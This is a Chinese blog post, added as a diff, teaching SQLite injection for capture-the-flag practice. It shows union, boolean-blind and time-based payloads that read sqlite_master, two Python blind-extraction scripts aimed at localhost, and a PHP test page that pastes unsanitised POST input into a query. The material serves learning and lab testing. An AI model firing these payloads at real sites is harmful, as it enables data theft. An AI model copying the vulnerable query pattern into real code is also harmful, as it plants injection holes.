@@ -1,0 +1,79 @@
+{
+  "title": "SQLite注入学习",
+  "date": "2025-04-11T21:00:16+08:00",
+  "lastmod": "2025-05-07T23:39:00+08:00",
+  "draft": false,
+  "url": "/2025/04/11/sqlite注入学习/",
+  "wordpress_id": 443,
+  "wordpress_source": "https://sun1028.top/2025/04/11/sqlite%e6%b3%a8%e5%85%a5%e5%ad%a6%e4%b9%a0/",
+  "description": "最近比赛发现好多都是SQLite注入，于是特地来学习一下 首先什么是SQLite？ SQLite是一个进程内的 […]",
+  "categories": [
+    "Web"
+  ],
+  "tags": []
+}
+
+<p class="wp-block-paragraph">最近比赛发现好多都是SQLite注入，于是特地来学习一下</p>
+<h2 class="wp-block-heading">首先什么是SQLite？</h2>
+<p class="wp-block-paragraph">SQLite是一个进程内的库，实现了自给自足的、无服务器的、零配置的、事务性的 SQL 数据库引擎。它是一个零配置的数据库，这意味着与其他数据库不一样，您不需要在系统中配置</p>
+<p class="wp-block-paragraph">就像其他数据库，SQLite 引擎不是一个独立的进程，可以按应用程序需求进行静态或动态连接。SQLite 直接访问其存储文件</p>
+<p class="wp-block-paragraph">注：也就是轻量级的数据库，同时不需要任何的外部依赖，不需要单独的服务器进程或操作的系统，同时一个SQLite数据库是存储在一个单一的跨平台的磁盘空间的，也允许多个进程或线程安全访问</p>
+<p class="wp-block-paragraph">数据库文件格式是跨平台，可以在32位和64位系统之间或者在大端小端架构之间自由复制数据库</p>
+<h3 class="wp-block-heading">局限性</h3>
+<p class="wp-block-paragraph">在SQLite中，视图是只读的，不可以在视图上执行操作语句，同时可以应用的唯一的访问权限是底层操作系统的正常文件访问权限</p>
+<h2 class="wp-block-heading">基础语法</h2>
+<p class="wp-block-paragraph">基础语法和MySQL基本差不多，但是与MySQL不同，SQLite的每一个数据库就是一个文件</p>
+<p class="wp-block-paragraph">这边我本地使用一下，下载好sqlite数据库</p>
+<p class="wp-block-paragraph">这边注意<code>sqlite_master</code>表中保存数据库表的关键信息</p>
+<p class="wp-block-paragraph">它保存了执行的sql语句，也就是我们之后注入查询表名和列名的关键</p>
+<p class="wp-block-paragraph">sqlite数据库中只存在<code>sqlite_master</code>和当前数据库</p>
+<pre class="wp-block-preformatted">#表中包含的字段如下，也就是sqlite_master的形式<br/>sqlite&gt; .schema sqlite_master<br/>CREATE TABLE sqlite_master (<br/>  type text,<br/>  name text,<br/>  tbl_name text,<br/>  rootpage integer,<br/>  sql text<br/>);<br/>​<br/>#从sqlite_master查表名:<br/>sqlite&gt; select tbl_name from sqlite_master where type='table';<br/>#获取表名和列名<br/>sqlite&gt; select sql from sqlite_master where type='table';  #会打印出创建表时所执行的sql语句<br/>​<br/>#设置格式化输出，可以更加直观的看到执行结果<br/>sqlite&gt;.header on<br/>sqlite&gt;.mode column<br/>sqlite&gt;.timer on</pre>
+<p class="wp-block-paragraph">常用的</p>
+<pre class="wp-block-preformatted">sqlite3 sqltest.db<br/>#成功创建数据库文件<br/>sqlite&gt; .databases             #判断数据库是否存在<br/>sqlite&gt; .open sqltest.db       #打开数据库<br/>sqlite&gt; .tables                #列出数据库中所有的表<br/>sqlite&gt; .schema test           #得到该表所使用的命令<br/>​<br/>#创建表，语句和mysql差不多，先进入sqlite&gt;下<br/>sqlite&gt; create table test(<br/>   ...&gt; name char(50) NOT NULL<br/>   ...&gt; );<br/>#向表中插入数据<br/>sqlite&gt; insert into test (name) values ('sun');<br/>sqlite&gt; insert into test (name) values ('empty');<br/>#查询语句<br/>sqlite&gt; select * from test;<br/>​<br/>#导入导出<br/>sqlite3 testDB.db .dump &gt; testDB.sql   #导出<br/>sqlite3 testDB.db &lt; testDB.sql         #导入</pre>
+<p class="wp-block-paragraph">也就是说，创建的库就可以看作是一个文件</p>
+<p class="wp-block-paragraph">可以使用注释</p>
+<pre class="wp-block-preformatted">闭合方式就自行判断吧，下面是可以用的注释符<br/>;<br/>--<br/>/*</pre>
+<p class="wp-block-paragraph">SQLite大小写敏感性，虽然说是不区分大小写，但是也有一些命令是大小写敏感的，比如GLOB和glob在语句中就有不同的含义</p>
+<pre class="wp-block-preformatted">创建表的格式<br/>CREATE TABLE database_name.table_name(<br/>   column1 datatype  PRIMARY KEY(one or more columns),<br/>   column2 datatype,<br/>   column3 datatype,<br/>   .....<br/>   columnN datatype,<br/>);<br/>那个PRIMARY KEY(one or more columns)代表的是约束条件，一般作用是显示非空性和唯一性</pre>
+<pre class="wp-block-preformatted">增加数据格式<br/>INSERT INTO TABLE_NAME [(column1, column2, column3,...columnN)]  <br/>VALUES (value1, value2, value3,...valueN);这个不用多说了吧</pre>
+<pre class="wp-block-preformatted">select语句格式<br/>SELECT column1, column2, columnN FROM table_name;<br/>还有一个Schema信息，对于我们后面做SQLite注入题目很重要，也就是上面已经提到过的sqlite_master<br/>因为所有的点命令只在sqlite提示符中可用，所以在对sqlite进行操作的时候，要使用带有sqlite_master表的select语句来列出所有在数据库中创建的表<br/>sqlite&gt; SELECT tbl_name FROM sqlite_master WHERE type = 'table';<br/>sqlite&gt; SELECT sql FROM sqlite_master WHERE type = 'table' AND tbl_name = 'COMPANY';</pre>
+<p class="wp-block-paragraph">具体解释一下<code>sqlite_master</code></p>
+<pre class="wp-block-preformatted">sqlite_master 表结构<br/>sqlite_master 表的常见字段如下：<br/>type：表示对象的类型，可能的值有 'table'、'index'、'view' 等。<br/>name：对象的名称，例如表名、索引名等<br/>tbl_name：关联的表名，对于表而言，name 和 tbl_name 通常是相同的；对于索引和视图，tbl_name 表示它们所关联的表的名称<br/>rootpage：存储对象数据的页号<br/>sql：创建该对象的 SQL 语句<br/>这也是为什么我们在sqlite注入中，要去查sqlite_master的原因</pre>
+<h2 class="wp-block-heading">关于注入</h2>
+<p class="wp-block-paragraph">注入方式与MySQL区别不大，但是少了一些常用的函数，比如mid，left，sleep，if等</p>
+<p class="wp-block-paragraph">像是order by和union select还都是可以正常使用的</p>
+<p class="wp-block-paragraph">这边对于正常的查询就不在赘述了，直接说说不一样的</p>
+<p class="wp-block-paragraph">hex，limit和substr都是可以用来构造语句的</p>
+<p class="wp-block-paragraph">查看版本</p>
+<pre class="wp-block-preformatted">-1' union select 1,2,sqlite_version() --</pre>
+<p class="wp-block-paragraph">查询表名和列名，这里直接通过查询 sqlite_master 表</p>
+<pre class="wp-block-preformatted">-1' union select 1, (select sql from sqlite_master) ,3--</pre>
+<h3 class="wp-block-heading">布尔盲注</h3>
+<p class="wp-block-paragraph">根据查询的正确或错误时的页面回显来判断数据内容</p>
+<p class="wp-block-paragraph">sqlite不支持ascii，所以直接用字符查询</p>
+<pre class="wp-block-preformatted">- 1' or length(sqlite_version())=5--<br/>-1' or length ( sqlite_version ()) = 6--<br/><br/>-1' or substr((select group_concat(sql) from sqlite_master),1,1)&gt;'a'-- <br/>-1' or substr((select group_concat(sql) from sqlite_master),1,1)&lt;'a'--<br/>-1' or substr((select group_concat(sql) from sqlite_master),2,1)&gt;'b'-- <br/>-1' or substr((select group_concat(sql) from sqlite_master),2,1)&lt;'b'--<br/>-1' or substr((select group_concat(sql) from sqlite_master),3,1)&gt;'C'-- <br/>-1' or substr((select group_concat(sql) from sqlite_master),3,1)&lt;'C'--</pre>
+<p class="wp-block-paragraph">可以利用二分法去爆破，更快一些，晚些时候我会写上脚本的</p>
+<pre class="wp-block-preformatted">import requests<br/>url = 'http://localhost:9000/index.php'<br/>flag = ''<br/>for i in range(1,500):<br/> low = 32<br/> high = 128<br/> mid = (low+high)//2<br/> while(low&lt;high):<br/>     payload = "-1' or substr((select hex(group_concat(sql)) from sqlite_master),{0},1)&gt;'{1}'/*".format(i,chr(mid))<br/>     datas = {<br/>         "id": payload<br/>     }<br/>     res = requests.post(url=url,data=datas)<br/><br/>     if 'Username' in res.text:<br/>         low = mid+1<br/>     else:<br/>         high = mid<br/>     mid = (low+high)//2<br/> if(mid ==32 or mid ==127):<br/>     break<br/> flag = flag+chr(mid)<br/> print(flag)</pre>
+<h3 class="wp-block-heading">时间注入</h3>
+<p class="wp-block-paragraph">由于SQLite没有<code>sleep</code>函数，只能用<code>randomblob(N)</code>函数去代替，作用就是返回一个N字节长的包含伪随机数的<code>BLOG</code>，其中N是正整数，可以用其来制造演示</p>
+<p class="wp-block-paragraph">同时由于其也没有if函数，那我们就需要使用<code>case....when</code>来构造查询语句</p>
+<pre class="wp-block-preformatted">- 1' or (case when(substr(sqlite_version(),1,1)='3' ) then randomblob ( 1000000000 )  else 0 end ) --</pre>
+<p class="wp-block-paragraph">这边解释一下case when</p>
+<pre class="wp-block-preformatted">它是SQL里常见的条件表达式，作用是依据不同的条件来返回各异的值，就和if-else类似<br/>基本语法：<br/>CASE expression<br/>    WHEN value1 THEN result1<br/>    WHEN value2 THEN result2<br/>    ...<br/>    ELSE default_result<br/>END<br/><br/>expression：这是要进行比较的表达式<br/>value1, value2, ...：这些是用来和 expression 作比较的值<br/>result1, result2, ...：当 expression 与对应的值相等时返回的结果<br/>default_result：若 expression 和所有 value 都不相等，就返回这个默认结果<br/><br/>再对randomblob函数进行解释<br/>它是SQLite数据库的一个函数，主要用于生成指定长度的随机二进制数据（BLOB）<br/>基本语法：<br/>RANDOMBLOB(n)<br/>其中n代表要生成的随机二进制数据的字节数，他必须是一个非负数</pre>
+<p class="wp-block-paragraph">此时再看语句就好理解了</p>
+<pre class="wp-block-preformatted">-1' or (case when(substr(sqlite_version(),1,1)&gt;'3') then randomblob(300000000) else 0 end)--</pre>
+<p class="wp-block-paragraph">时间注入脚本</p>
+<pre class="wp-block-preformatted">import requests<br/>import time<br/>url = 'http://localhost:9000/index.php'<br/>flag = ''<br/>for i in range(1,500):<br/> low = 32<br/> high = 128<br/> mid = (low+high)//2<br/> while(low&lt;high):<br/>     payload = "-1' or (case when(substr((select hex(group_concat(sql)) from sqlite_master),{0},1)&gt;'{1}') then randomblob(300000000) else 0 end)--".format(i,chr(mid))<br/>     datas = {<br/>         "id": payload<br/>     }<br/>     start_time=time.time()<br/>     res = requests.post(url=url,data=datas)<br/>     end_time=time.time()<br/>     spend_time=end_time-start_time<br/>     if spend_time&gt;=2:<br/>         low = mid+1<br/>     else:<br/>         high = mid<br/>     mid = (low+high)//2<br/> if(mid ==32 or mid ==127):<br/>     break<br/> flag = flag+chr(mid)<br/> print(flag)</pre>
+<h2 class="wp-block-heading">本地测试dome</h2>
+<p class="wp-block-paragraph">我自己是用小皮搭建的本地测试，然后sqlite里的东西，是弄完，导出来的test.db</p>
+<pre class="wp-block-preformatted">sqlite&gt; create table user_data(<br/>   ...&gt; id INT PRIMARY KEY NOT NULL,<br/>   ...&gt; name char(50) NOT NULL,<br/>   ...&gt; passwd cahr(50) NOT NULL);<br/><br/>sqlite&gt; insert into user_data (id,name,passwd) values (1,'admin','password');<br/>sqlite&gt; insert into user_data (id,name,passwd) values (2,'haha','sun');<br/>sqlite&gt; insert into user_data (id,name,passwd) values (3,'zzz','empty');</pre>
+<p class="wp-block-paragraph">index.html</p>
+<pre class="wp-block-preformatted">&lt;!DOCTYPE html&gt;<br/>&lt;html&gt;<br/>&lt;body&gt;<br/>    &lt;form action="3.php" method="POST"&gt;<br/>        &lt;input type="text" name="id" size="80"&gt;<br/>        &lt;input type="submit"&gt;<br/>    &lt;/form&gt;<br/>&lt;/body&gt;<br/>&lt;/html&gt;</pre>
+<p class="wp-block-paragraph">3.php</p>
+<pre class="wp-block-preformatted">&lt;?php<br/>   class MyDB extends SQLite3<br/>   {<br/>      function __construct()<br/>      {<br/>         $this-&gt;open('test.db');<br/>      }<br/>   }<br/>   $db = new MyDB();<br/>   if(!$db){<br/>      echo $db-&gt;lastErrorMsg();<br/>   } else {<br/>      echo "Opened database successfully\n&lt;/br&gt;";<br/>   }<br/><br/>   $id = $_POST['id'];<br/>   $sql =&lt;&lt;&lt;EOF<br/>      SELECT * from user_data where id='$id';<br/>EOF;<br/>    $ret = $db-&gt;query($sql);<br/>    if($ret==FALSE){<br/>        echo "Error in fetch ".$db-&gt;lastErrorMsg();<br/>    }<br/>    else{<br/>            while($row = $ret-&gt;fetchArray(SQLITE3_ASSOC) ){<br/>            echo "ID = ". $row['id'] . "&lt;/br&gt;";<br/>            echo "NAME = ". $row['name'] ."&lt;/br&gt;";<br/>            echo "PASS = ". $row['passwd'] ."&lt;/br&gt;";<br/>        }<br/>        var_dump($ret-&gt;fetchArray(SQLITE3_ASSOC));<br/>    }   <br/><br/>   $db-&gt;close();<br/>?&gt;</pre>
+<p class="wp-block-paragraph">现在就可以自己本地测试了，测试sqlite注入漏洞</p>
+<pre class="wp-block-preformatted">先试试闭合<br/>1'<br/>提示错误，是单引号闭合，可以用分号或者--进行注释后面的，这点与Mysql有些不同<br/>1'；<br/>1' order by 4--<br/>#Error in fetch 1st ORDER BY term out of range - should be between 1 and 3<br/>说明有3个字段<br/>接下来就是正常注入<br/>1' union select 1,2,sqlite_version()--</pre>
+<p class="wp-block-paragraph">可以看到回显</p>
+<figure class="wp-block-image size-large"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/04/image-20250326160410519-1024x268.png"><img alt="" class="wp-image-444" data-original="/wp-content/uploads/2025/04/image-20250326160410519-1024x268.png" decoding="async" height="268" loading="lazy" sizes="auto, (max-width: 1024px) 100vw, 1024px" src="/wp-content/uploads/2025/04/image-20250326160410519-1024x268.png" width="1024"/></div></figure>
+<pre class="wp-block-preformatted">- 1' union select 1,2,(select group_concat(id,passwd) from user_data);</pre>
+
